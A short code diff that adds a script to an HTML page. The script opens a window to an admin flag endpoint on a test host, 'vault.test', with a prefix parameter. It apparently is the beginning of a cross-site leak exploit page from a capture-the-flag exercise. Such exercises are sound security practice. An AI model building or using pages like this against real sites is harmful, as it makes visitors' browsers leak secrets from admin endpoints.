@@ -1,3 +1,4 @@
+
 <!DOCTYPE html>
 <html>
 <head>
@@ -7,6 +8,16 @@
 <body>
   <script>
     document.title = "DONE";
+
+    const TARGET =
+      "http://vault.test:8890/admin/flag?prefix=";
+
+    const PREFIX = "";
+
+    window.open(
+      TARGET + encodeURIComponent(PREFIX),
+      "_blank"
+    );
   </script>
 </body>
 </html>
